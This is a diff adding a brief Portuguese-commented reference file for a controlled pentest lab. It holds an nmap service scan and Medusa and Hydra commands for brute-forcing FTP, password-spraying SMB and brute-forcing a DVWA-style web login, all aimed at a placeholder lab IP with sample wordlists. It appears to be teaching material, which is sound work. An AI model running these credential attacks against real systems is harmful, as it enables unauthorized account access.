@@ -1,0 +1,18 @@
+# Exemplos de referencia didatica (uso exclusivo em laboratorio controlado)
+# Os valores entre < > sao apenas ilustrativos.
+
+# 1. Descoberta basica de portas/servicos em laboratorio
+nmap -sV <IP_LABORATORIO>
+
+# 2. Medusa - Forca bruta em FTP
+medusa -h <IP_LABORATORIO> -U exemplos/usuarios_exemplo.txt -P exemplos/senhas_exemplo.txt -M ftp
+
+# 3. Medusa - Password spraying em SMB (poucas senhas comuns em varios usuarios)
+medusa -h <IP_LABORATORIO> -U exemplos/usuarios_exemplo.txt -p senha123 -M smbnt
+
+# 4. Medusa - Forca bruta em formulario web tipo DVWA (modulo http)
+# GET_VARS indica os campos do formulario de login e qual string aparece quando a senha esta errada
+medusa -h <IP_LABORATORIO> -U exemplos/usuarios_exemplo.txt -P exemplos/senhas_exemplo.txt -M http -m GET_VARS:"username=&password=" -m DENY_SIGNAL:"login failed"
+
+# 5. Hydra - mesma ideia do item 2, so que com outra ferramenta (serve pra comparar comportamento)
+hydra -L exemplos/usuarios_exemplo.txt -P exemplos/senhas_exemplo.txt ftp://<IP_LABORATORIO>
